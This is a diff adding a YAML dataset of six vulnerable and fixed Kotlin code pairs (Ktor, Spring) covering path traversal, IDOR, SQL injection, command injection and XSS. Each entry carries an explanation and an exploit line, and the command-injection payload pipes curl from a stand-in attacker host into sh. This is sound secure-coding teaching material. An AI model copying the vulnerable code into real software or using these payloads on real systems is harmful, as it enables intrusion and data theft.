@@ -1,0 +1,306 @@
+# Curated vulnerable / fixed pairs - Kotlin core access-control and injection patterns (Ktor, Spring).
+# The language field is `java` because retrieval works per language family; the code itself is Kotlin.
+# `// VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: kotlin-core-path-ktor-prefix-boundary
+  language: java
+  framework: Kotlin Ktor
+  cwe: CWE-22
+  severity: high
+  title: Ktor theme asset check compares canonical paths as plain strings
+  vulnerable: |
+    private val themeRoot = File("/srv/shop/themes").canonicalFile
+
+    private fun findAsset(name: String): File? {
+        val target = File(themeRoot, name).canonicalFile
+        val inside = target.path.startsWith(themeRoot.path) // VULN
+        return target.takeIf { inside && it.isFile }
+    }
+
+    fun Route.themeAssets() {
+        get("/theme-asset") {
+            val name = call.request.queryParameters["file"]
+                ?: return@get call.respond(HttpStatusCode.BadRequest)
+            val asset = findAsset(name)
+                ?: return@get call.respond(HttpStatusCode.NotFound)
+            call.respondFile(asset)
+        }
+    }
+  fixed: |
+    private val themeRoot = File("/srv/shop/themes").canonicalFile
+
+    private fun findAsset(name: String): File? {
+        val target = File(themeRoot, name).canonicalFile
+        val inside = target.toPath().startsWith(themeRoot.toPath())
+        return target.takeIf { inside && it.isFile }
+    }
+
+    fun Route.themeAssets() {
+        get("/theme-asset") {
+            val name = call.request.queryParameters["file"]
+                ?: return@get call.respond(HttpStatusCode.BadRequest)
+            val asset = findAsset(name)
+                ?: return@get call.respond(HttpStatusCode.NotFound)
+            call.respondFile(asset)
+        }
+    }
+  explanation: >-
+    String.startsWith has no separator boundary, so /srv/shop/themes-private also starts with /srv/shop/themes
+    and passes the check. Path.startsWith compares complete path elements and rejects the sibling folder.
+  exploit: >-
+    GET /theme-asset?file=../themes-private/license.key
+  fix: >-
+    Canonicalize the target and compare Path objects, or compare strings against the root plus File.separator.
+
+- id: kotlin-core-idor-exposed-device-org
+  language: java
+  framework: Kotlin Ktor
+  cwe: CWE-639
+  severity: high
+  title: Exposed query loads a device by id without the organisation from the JWT
+  vulnerable: |
+    private fun findDevice(deviceId: Int): DeviceDto? = transaction {
+        Devices.selectAll()
+            .where { Devices.id eq deviceId } // VULN
+            .singleOrNull()
+            ?.let { DeviceDto(it[Devices.serial], it[Devices.location]) }
+    }
+
+    fun Route.deviceRoutes() = authenticate("api-jwt") {
+        get("/devices/{id}") {
+            val deviceId = call.parameters["id"]?.toIntOrNull()
+                ?: return@get call.respond(HttpStatusCode.BadRequest)
+            val device = findDevice(deviceId)
+                ?: return@get call.respond(HttpStatusCode.NotFound)
+            call.respond(device)
+        }
+    }
+  fixed: |
+    private fun findDevice(deviceId: Int, orgId: Int): DeviceDto? = transaction {
+        Devices.selectAll()
+            .where { (Devices.id eq deviceId) and (Devices.orgId eq orgId) }
+            .singleOrNull()
+            ?.let { DeviceDto(it[Devices.serial], it[Devices.location]) }
+    }
+
+    fun Route.deviceRoutes() = authenticate("api-jwt") {
+        get("/devices/{id}") {
+            val deviceId = call.parameters["id"]?.toIntOrNull()
+                ?: return@get call.respond(HttpStatusCode.BadRequest)
+            val orgId = call.principal<JWTPrincipal>()?.payload?.getClaim("org_id")?.asInt()
+                ?: return@get call.respond(HttpStatusCode.Forbidden)
+            val device = findDevice(deviceId, orgId)
+                ?: return@get call.respond(HttpStatusCode.NotFound)
+            call.respond(device)
+        }
+    }
+  explanation: >-
+    The authenticate block only requires a valid token; the query never uses the caller's organisation, so
+    every device id is readable. A type-safe query builder does not add authorization by itself.
+  exploit: >-
+    GET /devices/88 with a valid token that belongs to another organisation
+  fix: >-
+    Read the organisation from the verified JWT principal and combine it with the id in the where condition.
+
+- id: kotlin-core-idor-spring-playlist-owner
+  language: java
+  framework: Kotlin Spring
+  cwe: CWE-639
+  severity: high
+  title: Kotlin Spring controller renames a playlist without comparing its owner
+  vulnerable: |
+    @RestController
+    class PlaylistController(private val playlists: PlaylistRepository) {
+
+        private fun loadPlaylist(id: Long): Playlist =
+            playlists.findByIdOrNull(id) // VULN
+                ?: throw ResponseStatusException(HttpStatus.NOT_FOUND)
+
+        @PatchMapping("/playlists/{id}")
+        fun rename(
+            @PathVariable id: Long,
+            @RequestBody body: RenameRequest,
+            principal: Principal,
+        ): PlaylistView {
+            val playlist = loadPlaylist(id)
+            playlist.title = body.title
+            return PlaylistView.from(playlists.save(playlist))
+        }
+    }
+  fixed: |
+    @RestController
+    class PlaylistController(private val playlists: PlaylistRepository) {
+
+        private fun loadPlaylist(id: Long, username: String): Playlist {
+            val playlist = playlists.findByIdOrNull(id)
+                ?: throw ResponseStatusException(HttpStatus.NOT_FOUND)
+            if (playlist.ownerUsername != username) {
+                throw ResponseStatusException(HttpStatus.FORBIDDEN)
+            }
+            return playlist
+        }
+
+        @PatchMapping("/playlists/{id}")
+        fun rename(
+            @PathVariable id: Long,
+            @RequestBody body: RenameRequest,
+            principal: Principal,
+        ): PlaylistView {
+            val playlist = loadPlaylist(id, principal.name)
+            playlist.title = body.title
+            return PlaylistView.from(playlists.save(playlist))
+        }
+    }
+  explanation: >-
+    The principal is injected but never compared with the playlist owner, so any signed-in user can rename
+    any playlist by changing the id in the URL.
+  exploit: >-
+    PATCH /playlists/77 with {"title":"hacked"} while signed in as a user who does not own playlist 77
+  fix: >-
+    Compare the owner of the loaded entity with principal.name and throw 403 before modifying it.
+
+- id: kotlin-core-sqli-jdbc-string-template
+  language: java
+  framework: Kotlin Ktor
+  cwe: CWE-89
+  severity: critical
+  title: Kotlin string template places the city parameter inside a JDBC query
+  vulnerable: |
+    private val sortColumns = mapOf("price" to "nightly_price", "rating" to "avg_rating")
+
+    private fun searchHotels(ds: DataSource, city: String, sort: String?): List<Hotel> {
+        val column = sortColumns[sort] ?: "avg_rating"
+        val sql = "SELECT id, name FROM hotels WHERE city = '$city' ORDER BY $column" // VULN
+        return ds.connection.use { conn ->
+            conn.prepareStatement(sql).use { stmt ->
+                stmt.executeQuery().use { rs ->
+                    buildList { while (rs.next()) add(Hotel(rs.getLong("id"), rs.getString("name"))) }
+                }
+            }
+        }
+    }
+
+    fun Route.hotelSearch(ds: DataSource) = get("/hotels") {
+        val params = call.request.queryParameters
+        call.respond(searchHotels(ds, params["city"].orEmpty(), params["sort"]))
+    }
+  fixed: |
+    private val sortColumns = mapOf("price" to "nightly_price", "rating" to "avg_rating")
+
+    private fun searchHotels(ds: DataSource, city: String, sort: String?): List<Hotel> {
+        val column = sortColumns[sort] ?: "avg_rating"
+        val sql = "SELECT id, name FROM hotels WHERE city = ? ORDER BY $column"
+        return ds.connection.use { conn ->
+            conn.prepareStatement(sql).use { stmt ->
+                stmt.setString(1, city)
+                stmt.executeQuery().use { rs ->
+                    buildList { while (rs.next()) add(Hotel(rs.getLong("id"), rs.getString("name"))) }
+                }
+            }
+        }
+    }
+
+    fun Route.hotelSearch(ds: DataSource) = get("/hotels") {
+        val params = call.request.queryParameters
+        call.respond(searchHotels(ds, params["city"].orEmpty(), params["sort"]))
+    }
+  explanation: >-
+    '$city' is expanded before prepareStatement sees the text, so a quote in the parameter changes the query.
+    The $column template is harmless because its value always comes from the constant map.
+  exploit: >-
+    GET /hotels?city=x' UNION SELECT id, password_hash FROM users --
+  fix: >-
+    Use a ? placeholder with setString for the value and keep the allow-list map for the sort column.
+
+- id: kotlin-core-cmd-spring-git-branch
+  language: java
+  framework: Kotlin Spring
+  cwe: CWE-78
+  severity: critical
+  title: Commit counter interpolates a branch name into a shell command
+  vulnerable: |
+    @RestController
+    class CommitStatsController(private val projects: ProjectService) {
+
+        private fun countCommits(repoDir: File, branch: String): Int {
+            val process = ProcessBuilder("sh", "-c", "git rev-list --count $branch") // VULN
+                .directory(repoDir)
+                .start()
+            val output = process.inputStream.bufferedReader().use { it.readText() }
+            if (process.waitFor() != 0) throw ResponseStatusException(HttpStatus.NOT_FOUND)
+            return output.trim().toInt()
+        }
+
+        @GetMapping("/projects/{slug}/commit-count")
+        fun commitCount(@PathVariable slug: String, @RequestParam branch: String, user: Principal) =
+            mapOf("commits" to countCommits(projects.repoDirFor(slug, user.name), branch))
+    }
+  fixed: |
+    private val branchPattern = Regex("[A-Za-z0-9_][A-Za-z0-9._/-]{0,99}")
+
+    @RestController
+    class CommitStatsController(private val projects: ProjectService) {
+
+        private fun countCommits(repoDir: File, branch: String): Int {
+            if (!branchPattern.matches(branch)) throw ResponseStatusException(HttpStatus.BAD_REQUEST)
+            val process = ProcessBuilder("git", "rev-list", "--count", branch, "--")
+                .directory(repoDir)
+                .start()
+            val output = process.inputStream.bufferedReader().use { it.readText() }
+            if (process.waitFor() != 0) throw ResponseStatusException(HttpStatus.NOT_FOUND)
+            return output.trim().toInt()
+        }
+
+        @GetMapping("/projects/{slug}/commit-count")
+        fun commitCount(@PathVariable slug: String, @RequestParam branch: String, user: Principal) =
+            mapOf("commits" to countCommits(projects.repoDirFor(slug, user.name), branch))
+    }
+  explanation: >-
+    The branch name is expanded into text that sh parses, so ; or $( ) runs extra commands. Without a shell a
+    value such as --output=file could still act as a git option, which the first-character rule prevents.
+  exploit: >-
+    GET /projects/demo/commit-count?branch=main;curl http://attacker.tld/x|sh
+  fix: >-
+    Pass each argument separately to ProcessBuilder and accept only branch names that cannot start with a dash.
+
+- id: kotlin-core-xss-ktor-attribute
+  language: java
+  framework: Kotlin Ktor
+  cwe: CWE-79
+  severity: high
+  title: Ktor newsletter form echoes the email parameter into an attribute
+  vulnerable: |
+    private fun signupForm(email: String): String = """
+        <form method="post" action="/newsletter">
+          <input type="email" name="email" value="$email">
+          <button>Subscribe</button>
+        </form>
+    """.trimIndent()
+
+    fun Route.newsletterPage() {
+        get("/newsletter") {
+            val email = call.request.queryParameters["email"].orEmpty()
+            call.respondText(signupForm(email), ContentType.Text.Html) // VULN
+        }
+    }
+  fixed: |
+    private fun signupForm(email: String): String = """
+        <form method="post" action="/newsletter">
+          <input type="email" name="email" value="${email.escapeHTML()}">
+          <button>Subscribe</button>
+        </form>
+    """.trimIndent()
+
+    fun Route.newsletterPage() {
+        get("/newsletter") {
+            val email = call.request.queryParameters["email"].orEmpty()
+            call.respondText(signupForm(email), ContentType.Text.Html)
+        }
+    }
+  explanation: >-
+    A Kotlin string template performs no HTML encoding, so a double quote in the email closes the value
+    attribute and new markup follows. Ktor's escapeHTML encodes quotes as well as angle brackets.
+  exploit: >-
+    GET /newsletter?email="><script>alert(document.domain)</script>
+  fix: >-
+    Apply io.ktor.util.escapeHTML to the value where it is inserted, or build the page with the kotlinx.html DSL.
